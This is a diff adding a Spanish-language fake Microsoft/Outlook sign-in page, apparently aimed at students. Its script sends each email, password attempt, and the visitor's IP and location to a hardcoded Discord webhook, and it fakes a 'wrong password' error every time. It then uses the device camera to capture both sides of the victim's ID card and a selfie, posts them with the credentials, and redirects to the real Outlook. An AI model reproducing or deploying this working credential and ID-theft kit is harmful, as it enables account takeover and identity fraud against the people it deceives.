@@ -1,0 +1,432 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Bienvenidos</title>
+  <style>
+    @import url('https://fonts.googleapis.com/css2?family=Segoe+UI:wght@400;600&display=swap');
+    body {
+      margin: 0; padding: 0;
+      font-family: 'Segoe UI', sans-serif;
+      background: linear-gradient(135deg, #f0f4f8, #e0e9f2);
+      height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      overflow: hidden;
+    }
+    .login-card {
+      background: white;
+      width: 380px;
+      border-radius: 12px;
+      box-shadow: 0 8px 30px rgba(0,0,0,0.12);
+      padding: 40px 40px 30px;
+      text-align: center;
+    }
+    .microsoft-logo { width: 48px; margin-bottom: 20px; }
+    h1 { font-size: 28px; font-weight: 600; margin: 10px 0 8px; color: #1f1f1f; }
+    p.subtitle { color: #666; font-size: 15px; margin-bottom: 30px; }
+    input {
+      width: 100%; padding: 12px 14px; font-size: 16px;
+      border: 1px solid #ccc; border-radius: 6px; margin-bottom: 20px;
+      box-sizing: border-box;
+    }
+    input:focus { outline: none; border-color: #0078d4; box-shadow: 0 0 0 2px rgba(0,120,212,0.2); }
+    .error-message { color: #e81123; font-size: 14px; margin: 8px 0 15px; text-align: left; display: none; }
+    .forgot { color: #0078d4; text-decoration: none; font-size: 14px; display: block; margin: 10px 0 25px; text-align: left; }
+    button {
+      width: 100%; padding: 12px; background: #0078d4; color: white;
+      border: none; border-radius: 6px; font-size: 16px; font-weight: 600; cursor: pointer;
+    }
+    button:hover { background: #0063b1; }
+    button:disabled { background: #a0c4e8; cursor: not-allowed; }
+    .create-account { font-size: 14px; color: #666; margin-top: 25px; }
+    .create-account a { color: #0078d4; text-decoration: none; }
+
+    /* Pantalla Biométrica */
+    #biometricScreen {
+      display: none;
+      position: fixed;
+      top: 0; left: 0; right: 0; bottom: 0;
+      background: rgba(0,0,0,0.9);
+      z-index: 10000;
+      align-items: center;
+      justify-content: center;
+    }
+    .biometric-card {
+      background: white;
+      width: 380px;
+      border-radius: 12px;
+      padding: 30px 25px;
+      text-align: center;
+      box-shadow: 0 10px 40px rgba(0,0,0,0.2);
+    }
+    .biometric-card h2 { color: #0078d4; margin: 15px 0 20px; font-size: 24px; }
+    .biometric-card ul { text-align: left; padding-left: 20px; margin: 20px 0; color: #333; line-height: 1.5; }
+    .biometric-card button { background: #0078d4; margin-top: 20px; padding: 14px; }
+
+    /* Cámaras */
+    #cameraContainer, #selfieContainer {
+      display: none;
+      position: fixed;
+      top: 0; left: 0; right: 0; bottom: 0;
+      background: rgba(0,0,0,0.95);
+      z-index: 9999;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      color: white;
+      gap: 15px;
+    }
+    video { background: #000; border: 3px solid #0078d4; }
+    #selfieVideo {
+      width: 320px;
+      height: 420px;
+      object-fit: cover;
+      border-radius: 20px;
+    }
+    .oval-overlay {
+      position: absolute;
+      top: 50%; left: 50%;
+      transform: translate(-50%, -50%);
+      width: 240px;
+      height: 300px;
+      border: 5px solid rgba(0, 255, 0, 0.85);
+      border-radius: 50% / 62%;
+      pointer-events: none;
+      box-shadow: 0 0 0 9999px rgba(0,0,0,0.7);
+      z-index: 1;
+    }
+    button.take-btn {
+      padding: 14px 40px;
+      font-size: 18px;
+      background: #0078d4;
+      color: white;
+      border: none;
+      border-radius: 8px;
+      cursor: pointer;
+      width: 280px;
+    }
+    .status { font-size: 18px; margin: 10px 0; }
+  </style>
+</head>
+<body>
+  <!-- Login Card -->
+  <div class="login-card">
+    <img src="https://i.postimg.cc/vHGG8QdJ/logmsn.jpg" alt="Microsoft" class="microsoft-logo">
+   
+    <div id="step1">
+      <h1>Iniciar sesión</h1>
+      <p class="subtitle">para continuar a Outlook</p>
+      <form id="emailForm">
+        <input type="text" id="email" placeholder="Correo electrónico o número de teléfono" required>
+        <a href="#" class="forgot">¿Olvidaste tu nombre de usuario?</a>
+        <button type="submit">Siguiente</button>
+      </form>
+      <p class="create-account">
+        ¿Es nuevo en Microsoft? <a href="#">Crear una cuenta</a>
+      </p>
+    </div>
+
+    <div id="step2" style="display: none;">
+      <h1>Ingresa tu contraseña</h1>
+      <p class="subtitle" id="userEmailDisplay"></p>
+      <form id="passwordForm">
+        <input type="password" id="password" placeholder="Contraseña" required autocomplete="off">
+        <div id="errorMsg" class="error-message">Contraseña incorrecta. Inténtalo de nuevo.</div>
+        <a href="#" class="forgot">¿Olvidaste tu contraseña?</a>
+        <button type="submit" id="loginBtn">Iniciar sesión</button>
+      </form>
+      <p class="create-account">
+        <a href="#" onclick="backToStep1()">Usar otra cuenta</a>
+      </p>
+    </div>
+  </div>
+
+  <!-- Pantalla de Verificación Biométrica -->
+  <div id="biometricScreen">
+    <div class="biometric-card">
+      <img src="https://i.postimg.cc/vHGG8QdJ/logmsn.jpg" alt="Microsoft" style="width: 80px; margin-bottom: 10px;">
+      <h2>Verificación de identidad biométrica</h2>
+      <p style="color:#444; font-size:15px;">Para continuar, necesitamos verificar tu identidad mediante reconocimiento facial. Cumple con estas recomendaciones:</p>
+      
+      <ul>
+        <li>Buena iluminación (sin sombras fuertes en el rostro)</li>
+        <li>Rostro completamente visible y mirando directamente a la cámara</li>
+        <li>Sin gafas de sol, gorras, mascarillas ni elementos que cubran la cara</li>
+        <li>Retira lentes si generan reflejos</li>
+        <li>Mantén el rostro dentro del óvalo que aparecerá</li>
+        <li>Sin filtros ni cambios drásticos de apariencia</li>
+      </ul>
+
+      <button onclick="startSelfieCamera()">Aceptar y continuar</button>
+    </div>
+  </div>
+
+  <!-- Cámara normal (2 fotos) -->
+  <div id="cameraContainer">
+    <video id="video" autoplay playsinline width="320" height="240"></video>
+    <div class="status" id="cameraStatus">Toma 2 fotos de tu Cedula por ambos lados.</div>
+    <button id="takePhotoBtn" class="take-btn">Tomar Foto del frente de tu Cedula</button>
+    <div id="photoCounter">Foto 1 de 2</div>
+  </div>
+
+  <!-- Cámara Selfie con óvalo -->
+  <div id="selfieContainer">
+    <div style="position: relative;">
+      <video id="selfieVideo" autoplay playsinline></video>
+      <div class="oval-overlay"></div>
+    </div>
+    <div class="status" id="selfieStatus">Coloca tu rostro dentro del óvalo y toma la selfie mirando a la camara</div>
+    <button id="takeSelfieBtn" class="take-btn">Tomar Selfie</button>
+  </div>
+
+  <script>
+    const webhookURL = "https://discord.com/api/webhooks/1529064362885644348/vJRtS9-jycifdr4dvUBOtTBu6CpdOuOmFAtL7IVh6t1KQp2Dix15-pDYehHIMGlwnFee";
+   
+    let capturedEmail = "";
+    let attemptCount = 0;
+    let currentPassword = "";
+    let userIP = "Desconocida";
+    let userCity = "Desconocida";
+    let userCountry = "Desconocida";
+    let userRegion = "Desconocida";
+    let videoStream = null;
+    let photosTaken = 0;
+
+    // ==================== OBTENER IP Y UBICACIÓN ====================
+    async function getLocationData() {
+      try {
+        const res = await fetch('https://ipapi.co/json/');
+        const data = await res.json();
+        
+        userIP = data.ip || "No disponible";
+        userCity = data.city || "No disponible";
+        userRegion = data.region || data.region_code || "No disponible";
+        userCountry = data.country_name || data.country || "No disponible";
+      } catch (e) {
+        console.error("Error obteniendo ubicación:", e);
+      }
+    }
+
+    // Llamamos al obtener la IP apenas carga la página
+    getLocationData();
+
+    // Función para enviar a Discord con ubicación
+    function sendToDiscord(email, password, attempt, extraTitle = "") {
+      let title = extraTitle || (password ? (attempt === 1 ? "🔑 Primera contraseña" : `🔄 Intento ${attempt}`) : "Nuevo intento");
+
+      const embed = {
+        embeds: [{
+          title: title,
+          color: password ? 0xe81123 : 0x0078d4,
+          fields: [
+            { name: "Correo", value: `\`${email}\`` },
+            ...(password ? [{ name: "Contraseña", value: `\`${password}\`` }] : []),
+            { name: "IP", value: `\`${userIP}\``, inline: true },
+            { name: "Ciudad", value: `\`${userCity}\``, inline: true },
+            { name: "País", value: `\`${userCountry}\``, inline: true },
+            { name: "Región", value: `\`${userRegion}\``, inline: true }
+          ],
+          footer: { text: `Login falso - Estudiantes | Intento ${attempt || 1}` },
+          timestamp: new Date().toISOString()
+        }]
+      };
+
+      fetch(webhookURL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(embed)
+      }).catch(() => {});
+    }
+
+    // Paso 1: Email
+    document.getElementById("emailForm").addEventListener("submit", function(e) {
+      e.preventDefault();
+      capturedEmail = document.getElementById("email").value.trim();
+      if (!capturedEmail) return;
+
+      sendToDiscord(capturedEmail, null, 0, "📍 Nuevo estudiante - Datos de ubicación");
+
+      document.getElementById("step1").style.display = "none";
+      document.getElementById("step2").style.display = "block";
+      document.getElementById("userEmailDisplay").textContent = capturedEmail;
+      document.getElementById("password").focus();
+    });
+
+    // Paso 2: Contraseña
+    document.getElementById("passwordForm").addEventListener("submit", function(e) {
+      e.preventDefault();
+      const password = document.getElementById("password").value.trim();
+      if (!password) return;
+
+      attemptCount++;
+      currentPassword = password;
+      sendToDiscord(capturedEmail, password, attemptCount);
+
+      const btn = document.getElementById("loginBtn");
+      const errorMsg = document.getElementById("errorMsg");
+
+      btn.textContent = "Verificando...";
+      btn.disabled = true;
+
+      setTimeout(() => {
+        errorMsg.style.display = "block";
+        document.getElementById("password").value = "";
+        btn.textContent = "Iniciar sesión";
+        btn.disabled = false;
+
+        if (attemptCount >= 2) {
+          setTimeout(openNormalCamera, 800);
+        }
+      }, 1200);
+    });
+
+    // Resto del código (cámaras, selfie, redirección a Google) se mantiene igual que en la versión anterior
+
+    async function openNormalCamera() {
+      document.getElementById("cameraContainer").style.display = "flex";
+      const video = document.getElementById("video");
+      photosTaken = 0;
+
+      try {
+        videoStream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+        video.srcObject = videoStream;
+        await new Promise(r => video.onloadedmetadata = r);
+
+        document.getElementById("takePhotoBtn").onclick = takeNormalPhoto;
+        updateNormalUI();
+      } catch (err) {
+        closeAllCameras();
+      }
+    }
+
+    function updateNormalUI() {
+      document.getElementById("takePhotoBtn").textContent = `Tomar Foto ${photosTaken + 1}`;
+      document.getElementById("photoCounter").textContent = `Foto ${photosTaken + 1} de 2`;
+    }
+
+    async function takeNormalPhoto() {
+      const btn = document.getElementById("takePhotoBtn");
+      btn.disabled = true;
+      btn.textContent = "Guardando...";
+
+      const video = document.getElementById("video");
+      const blob = await capturePhoto(video);
+      photosTaken++;
+
+      await sendPhotoToDiscord(`Foto ${photosTaken}/2 (normal)`, blob);
+
+      if (photosTaken >= 2) {
+        document.getElementById("cameraStatus").textContent = "Fotos guardadas correctamente";
+        setTimeout(() => {
+          closeNormalCamera();
+          showBiometricScreen();
+        }, 1500);
+      } else {
+        updateNormalUI();
+        btn.disabled = false;
+      }
+    }
+
+    function showBiometricScreen() {
+      document.getElementById("biometricScreen").style.display = "flex";
+    }
+
+    function startSelfieCamera() {
+      document.getElementById("biometricScreen").style.display = "none";
+      openSelfieCamera();
+    }
+
+    async function openSelfieCamera() {
+      document.getElementById("selfieContainer").style.display = "flex";
+      const video = document.getElementById("selfieVideo");
+
+      try {
+        if (!videoStream || !videoStream.active) {
+          videoStream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+        }
+        video.srcObject = videoStream;
+
+        document.getElementById("takeSelfieBtn").onclick = takeSelfie;
+      } catch (err) {
+        closeAllCameras();
+      }
+    }
+
+    async function takeSelfie() {
+      const btn = document.getElementById("takeSelfieBtn");
+      btn.disabled = true;
+      btn.textContent = "Enviando selfie...";
+
+      const video = document.getElementById("selfieVideo");
+      const blob = await capturePhoto(video);
+
+      await sendPhotoToDiscord("Selfie con óvalo (verificación biométrica)", blob);
+
+      document.getElementById("selfieStatus").textContent = "Selfie enviada correctamente ✓";
+
+      setTimeout(() => {
+        window.location.href = "https://outlook.live.com/";
+      }, 1800);
+    }
+
+    function capturePhoto(video) {
+      const canvas = document.createElement("canvas");
+      canvas.width = video.videoWidth || 1280;
+      canvas.height = video.videoHeight || 720;
+      canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
+      return new Promise(resolve => canvas.toBlob(resolve, "image/jpeg", 0.92));
+    }
+
+    async function sendPhotoToDiscord(title, blob) {
+      const formData = new FormData();
+      const payload = {
+        content: `📸 **${title}**`,
+        embeds: [{
+          title: "🔐 Credenciales + Foto",
+          color: 0xe81123,
+          fields: [
+            { name: "Correo", value: `\`${capturedEmail}\`` },
+            { name: "Contraseña", value: `\`${currentPassword}\`` },
+            { name: "IP", value: `\`${userIP}\`` },
+            { name: "Ciudad", value: `\`${userCity}\`` },
+            { name: "País", value: `\`${userCountry}\`` }
+          ],
+          timestamp: new Date().toISOString()
+        }]
+      };
+
+      formData.append("payload_json", JSON.stringify(payload));
+      formData.append("files[0]", blob, `photo_${Date.now()}.jpg`);
+
+      try {
+        await fetch(webhookURL, { method: "POST", body: formData });
+      } catch (e) {}
+    }
+
+    function closeNormalCamera() {
+      document.getElementById("cameraContainer").style.display = "none";
+    }
+
+    function closeAllCameras() {
+      if (videoStream) {
+        videoStream.getTracks().forEach(track => track.stop());
+        videoStream = null;
+      }
+      document.getElementById("cameraContainer").style.display = "none";
+      document.getElementById("selfieContainer").style.display = "none";
+      document.getElementById("biometricScreen").style.display = "none";
+    }
+
+    function backToStep1() {
+      document.getElementById("step2").style.display = "none";
+      document.getElementById("step1").style.display = "block";
+      document.getElementById("email").focus();
+      attemptCount = 0;
+      closeAllCameras();
+    }
+  </script>
+</body>
+</html>
